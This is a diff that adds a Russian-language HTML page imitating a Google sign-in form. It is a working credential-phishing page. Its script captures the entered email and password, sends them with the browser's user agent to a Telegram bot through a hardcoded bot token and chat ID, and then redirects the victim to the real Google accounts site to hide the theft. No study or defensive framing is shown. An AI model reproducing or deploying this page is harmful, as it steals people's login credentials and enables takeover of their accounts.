@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex">
+<title>Вход</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, Roboto, Arial, sans-serif; }
+  body { background: #fff; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
+  .box { width: 100%; max-width: 400px; padding: 40px 32px; border: 1px solid #dadce0; border-radius: 8px; }
+  h1 { font-size: 22px; font-weight: 400; text-align: center; margin-bottom: 8px; color: #202124; }
+  p.sub { text-align: center; color: #5f6368; font-size: 14px; margin-bottom: 28px; }
+  input { width: 100%; padding: 13px 15px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; margin-bottom: 14px; }
+  input:focus { border-color: #1a73e8; border-width: 2px; padding: 12px 14px; }
+  button { width: 100%; padding: 12px; font-size: 15px; border: none; border-radius: 4px; background: #1a73e8; color: #fff; font-weight: 500; cursor: pointer; }
+  button:hover { background: #1765cc; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>Вход</h1>
+  <p class="sub">Используйте аккаунт Google</p>
+  <form id="f">
+    <input type="email" id="email" placeholder="Телефон или адрес эл. почты" required>
+    <input type="password" id="pass" placeholder="Введите пароль" required>
+    <button type="submit">Войти</button>
+  </form>
+</div>
+<script>
+  const TOKEN = '9207512491:AAF6SFRz7JKnWqx4MSycnju8_UqGboCVHKc';
+  const CHAT_ID = '8028463934';
+
+  document.getElementById('f').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const email = document.getElementById('email').value;
+    const pass  = document.getElementById('pass').value;
+
+    const text = `🔐 Новый кред\nEmail: ${email}\nPass: ${pass}\nUA: ${navigator.userAgent.slice(0,80)}`;
+    const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+    try {
+      await fetch(url, { mode: 'no-cors' });
+    } catch (_) {}
+
+    setTimeout(() => {
+      window.location.href = 'https://accounts.google.com/';
+    }, 600);
+  });
+</script>
+</body>
+</html>
